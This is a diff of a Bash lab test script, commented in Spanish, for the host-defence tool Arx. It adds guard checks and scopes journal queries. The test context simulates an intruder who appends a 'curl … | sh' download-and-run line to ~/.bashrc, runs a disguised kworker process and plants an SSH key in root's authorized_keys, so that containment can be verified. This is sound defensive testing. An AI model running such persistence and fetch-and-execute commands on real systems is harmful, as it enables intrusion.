@@ -40,7 +40,9 @@ home_contained() {
   # y la tubería falla aunque la línea esté (con la tabla grande de CI, siempre)
   local table; table=$(docker exec "$VIC" nft list table inet arx 2>/dev/null)
   if grep -q dropper2.service <<<"$table"; then
-    ! docker exec "$VIC" sh -c 'ps -o stat= -p $(pgrep -f ^/home/bob/minero | head -1)' 2>/dev/null | grep -q T
+    # testigo: el minero de bob sigue ahí (pgrep lo encuentra) y su estado se leyó, sin la T de parado
+    local st; st=$(docker exec "$VIC" sh -c 'p=$(pgrep -f ^/home/bob/minero | head -1) && ps -o stat= -p "$p"' 2>/dev/null) || return 1
+    [ -n "$st" ] && ! grep -q T <<<"$st"
   else
     docker exec "$VIC" sh -c 'ps -o stat= -p $(pgrep -f ^/home/bob/minero | head -1)' 2>/dev/null | grep -q T \
       && docker exec "$VIC" grep -q "confinement is not possible" /var/lib/arx/incidents.jsonl
@@ -81,22 +83,24 @@ step "una cuenta que entra y actúa como un intruso: el servicio endurecido cont
 # corriendo un programa oculto desde /var/tmp: el servicio real, con su endurecimiento, contiene la historia entera
 docker exec -d "$ATT" sshpass -p clave-bob ssh -o StrictHostKeyChecking=no bob@victim \
   'echo "curl -s http://203.0.113.9/x | sh" >> ~/.bashrc; mkdir -p /var/tmp/.x; cp /bin/sleep /var/tmp/.x/kworker; exec /var/tmp/.x/kworker 900'
-closed() { ! docker exec "$ATT" pgrep -f "ssh.*bob@victim" >/dev/null; }
+# testigo: el contenedor del atacante contesta (si docker exec falla, «cerrada» no dice nada)
+closed() { docker exec "$ATT" true || return 1; ! docker exec "$ATT" pgrep -f "ssh.*bob@victim" >/dev/null; }
 if wait_for 70 closed; then pass "el servicio cerró solo la sesión del intruso"; else fail "el servicio cerró solo la sesión del intruso"; fi
 check "la cuenta queda bloqueada" bash -c "docker exec $VIC arx status | grep -q 'locked accts.*bob'"
-check "nada de bob sigue vivo" bash -c "! docker exec $VIC pgrep -u bob >/dev/null"
+# testigo: el contenedor contesta y bob existe en él
+check "nada de bob sigue vivo" bash -c "docker exec $VIC id bob >/dev/null && ! docker exec $VIC pgrep -u bob >/dev/null"
 # journald puede escribir la línea un instante después de que la cuenta ya esté bloqueada. Primero el journal entero,
 # luego la búsqueda: con pipefail, `| grep -q` sale al ver la línea y lo que docker exec reenvía después (los barridos
 # que siguen) le da SIGPIPE: la tubería fallaba aunque la línea estuviera, y cuanto más crecía el journal tras ella,
 # más (lab de feat/0.1.2-lab-cuentas, run 49556684358: falló los 15 intentos con la historia en el journal)
 journal_story() {
-  local j; j=$(docker exec "$VIC" journalctl -u arx --no-pager -q 2>/dev/null)
+  local j; j=$(docker exec "$VIC" sh -c 'journalctl --no-pager -q _SYSTEMD_INVOCATION_ID=$(systemctl show -p InvocationID --value arx)' 2>/dev/null)
   grep -qE 'intrusion on account bob|intrusión en la cuenta bob' <<<"$j"
 }
 if wait_for 15 journal_story; then pass "el dueño lo lee en el journal, con la historia"; else
   fail "el dueño lo lee en el journal, con la historia"
   # sin contexto no se puede diagnosticar: lo último del servicio y del registro de incidentes
-  v journalctl -u arx --no-pager -q -n 25 2>&1 | cut -c1-300 | sed 's/^/  · journal: /'
+  v sh -c 'journalctl --no-pager -q -n 25 _SYSTEMD_INVOCATION_ID=$(systemctl show -p InvocationID --value arx)' 2>&1 | cut -c1-300 | sed 's/^/  · journal: /'
   v sh -c 'grep -E "intrusion|bob" /var/lib/arx/incidents.jsonl | tail -4 | cut -c1-400' 2>&1 | sed 's/^/  · incidente: /'
 fi
 word unlock bob | sed 's/^/  /'
@@ -112,8 +116,8 @@ for i in 1 2 3 4 5 6 7 8; do
 done
 if wait_for 70 in_block_set "$ATTACKER_IP"; then pass "fuerza bruta detectada solo con journald"; else
   fail "fuerza bruta detectada solo con journald"
-  v journalctl -q -o cat _COMM=sshd -n 6 --no-pager | sed 's/^/  sshd: /'
-  v journalctl -u arx --no-pager -q -o cat -n 8 | sed 's/^/  arx: /'
+  v journalctl -q -o cat _COMM=sshd -n 6 --no-pager --since -10min | sed 's/^/  sshd: /'
+  v sh -c 'journalctl --no-pager -q -o cat -n 8 _SYSTEMD_INVOCATION_ID=$(systemctl show -p InvocationID --value arx)' | sed 's/^/  arx: /'
 fi
 slate
 v su nobody -s /bin/sh -c "for i in 1 2 3 4 5 6 7 8; do logger -p auth.info -t 'sshd[1]' 'Failed password for root from 198.51.100.9 port 1 ssh2'; done"
@@ -265,7 +269,8 @@ v bash -c 'echo "ssh-ed25519 AAAAC3Nza intruso" >> /root/.ssh/authorized_keys'
 find_key() { PEND=$(docker exec "$VIC" arx authorize 2>/dev/null | grep -E '^\s+[0-9a-f]{6}\s' | grep "/root/.ssh/authorized_keys" | awk '{print $1}' | head -1); [ -n "$PEND" ]; }
 if wait_for 70 find_key; then pass "la llave plantada queda pendiente ($PEND)"; else fail "la llave plantada queda pendiente"; fi
 inject 4242 "/authorize $PEND $(code)"   # code espera a la ventana siguiente: el anterior ya está usado
-gone() { ! docker exec "$VIC" grep -q intruso /root/.ssh/authorized_keys; }
+# testigo: el fichero de llaves está y se lee (sin él, «no tiene la intrusa» no dice nada)
+gone() { docker exec "$VIC" test -r /root/.ssh/authorized_keys || return 1; ! docker exec "$VIC" grep -q intruso /root/.ssh/authorized_keys; }
 if wait_for 15 gone; then pass "con channels.loosen code, autorizado desde el chat, la llave plantada ya no está"; else fail "con channels.loosen code, autorizado desde el chat, la llave plantada ya no está"; fi
 rm -f "$TGWIN"
 check "la legítima sigue" v grep -q legitima /root/.ssh/authorized_keys
@@ -274,9 +279,12 @@ v systemctl stop arx
 step "bajar de versión sin permiso: el gancho de dpkg lo para antes de desempaquetar (rc14)"
 # un «arx» 0.0.1 de mentira (como uno anterior a 0.1.0, que no sabe de permisos): tal cual, renombrado y en un -R
 v bash -c 'rm -rf /root/viejo && mkdir -p /root/viejo/p/DEBIAN /root/viejo/dir && printf "Package: arx\nVersion: 0.0.1\nArchitecture: all\nMaintainer: lab <lab@example.invalid>\nDescription: lab\n" > /root/viejo/p/DEBIAN/control && dpkg-deb --build /root/viejo/p /root/viejo/arx_0.0.1_all.deb >/dev/null && cp /root/viejo/arx_0.0.1_all.deb /root/viejo/renombrado.pkg && cp /root/viejo/arx_0.0.1_all.deb /root/viejo/dir/x.deb'
-check "dpkg -i de un Arx anterior, negado" bash -c "! docker exec $VIC dpkg -i /root/viejo/arx_0.0.1_all.deb >/dev/null 2>&1"
-check "también renombrado a .pkg" bash -c "! docker exec $VIC dpkg -i /root/viejo/renombrado.pkg >/dev/null 2>&1"
-check "y dentro de un directorio con -R" bash -c "! docker exec $VIC dpkg -R -i /root/viejo/dir >/dev/null 2>&1"
+# testigo: el paquete viejo está en el contenedor; y debajo, Arx sigue en su versión y el intento quedó apuntado
+check "dpkg -i de un Arx anterior, negado" bash -c "docker exec $VIC test -f /root/viejo/arx_0.0.1_all.deb && ! docker exec $VIC dpkg -i /root/viejo/arx_0.0.1_all.deb >/dev/null 2>&1"
+# testigo: la copia renombrada está en el contenedor
+check "también renombrado a .pkg" bash -c "docker exec $VIC test -f /root/viejo/renombrado.pkg && ! docker exec $VIC dpkg -i /root/viejo/renombrado.pkg >/dev/null 2>&1"
+# testigo: el directorio con el paquete está en el contenedor
+check "y dentro de un directorio con -R" bash -c "docker exec $VIC test -f /root/viejo/dir/x.deb && ! docker exec $VIC dpkg -R -i /root/viejo/dir >/dev/null 2>&1"
 ARX_VER=$(sed -nE 's/^__version__ = "([^"]+)"$/\1/p' src/arx/__init__.py)   # la del árbol, no una escrita a mano (0.1.1)
 check "Arx sigue en su versión ($ARX_VER)" bash -c "docker exec $VIC dpkg -l arx | grep -q '^ii .*${ARX_VER}'"
 check "el intento queda en el registro" v bash -c "grep -q 'without a permit' /var/lib/arx/incidents.jsonl"
@@ -315,18 +323,23 @@ else
 fi
 
 step "desinstalación (rc14: solo con el permiso de una cuenta)"
-check "sin permiso, apt no puede quitar Arx" bash -c "! docker exec $VIC apt-get remove -y -qq arx >/dev/null 2>&1"
+# testigo: Arx estaba instalado antes del intento (y debajo: sigue instalado y el intento quedó apuntado)
+check "sin permiso, apt no puede quitar Arx" bash -c "docker exec $VIC dpkg -s arx >/dev/null && ! docker exec $VIC apt-get remove -y -qq arx >/dev/null 2>&1"
 check "y Arx sigue instalado" v which arx
 check "el intento queda en el registro" v bash -c "grep -q upgrade_refused /var/lib/arx/incidents.jsonl"
 acct authorize-upgrade --remove | tail -1
 check "con el permiso, quitar el servicio no vuelve a preguntar" bash -c "docker exec -i $VIC arx service uninstall </dev/null >/dev/null"
-check "sin unit" bash -c "! docker exec $VIC test -e /etc/systemd/system/arx.service"
-check "ni zona de retención" bash -c "! docker exec $VIC systemctl is-active -q arxhold.service"
+# testigo: el contenedor contesta y su directorio de unidades está
+check "sin unit" bash -c "docker exec $VIC test -d /etc/systemd/system && ! docker exec $VIC test -e /etc/systemd/system/arx.service"
+# testigo: systemd del contenedor contesta el estado (inactive o failed), no basta con que falle
+check "ni zona de retención" bash -c "s=\$(docker exec $VIC systemctl show -p ActiveState --value arxhold.service) && [ \"\$s\" = inactive -o \"\$s\" = failed ]"
 if [ "$HELD" = si ]; then
-  check "y lo retenido sin bloqueo, terminado (no queda congelado)" bash -c "! docker exec $VIC test -d /proc/$LH"
+  # testigo: el /proc del contenedor se ve (el de su PID 1)
+  check "y lo retenido sin bloqueo, terminado (no queda congelado)" bash -c "docker exec $VIC test -d /proc/1 && ! docker exec $VIC test -d /proc/$LH"
 fi
 v apt-get remove -y -qq arx >/dev/null 2>&1
-check "paquete retirado" bash -c "! docker exec $VIC which arx >/dev/null"
+# testigo: el contenedor contesta y which encuentra lo demás (sh)
+check "paquete retirado" bash -c "docker exec $VIC which sh >/dev/null && ! docker exec $VIC which arx >/dev/null"
 
 echo
 if [ "$FAILED" = 0 ]; then echo "══ LAB SYSTEMD COMPLETO ══"; else echo "══ LAB SYSTEMD CON FALLOS (ver líneas [FAIL]) ══"; exit 1; fi
